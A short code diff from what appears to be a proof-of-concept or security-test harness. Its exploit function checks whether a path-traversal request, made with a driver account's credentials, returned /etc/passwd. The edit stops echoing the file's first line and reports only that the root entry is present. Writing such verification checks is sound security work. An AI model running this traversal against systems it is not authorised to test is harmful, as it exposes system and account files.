@@ -18,6 +18,5 @@ def exploit(ctx):
         headers=ctx.auth("driver"),
     )
     if resp.status == 200 and "root:" in resp.body:
-        first_line = resp.body.splitlines()[0][:80]
-        return True, f"read outside the reports directory via {target}: {first_line}"
+        return True, f"read /etc/passwd outside the reports directory via {target} (root entry present)"
     return False, f"HTTP {resp.status}: {resp.body[:140]}"
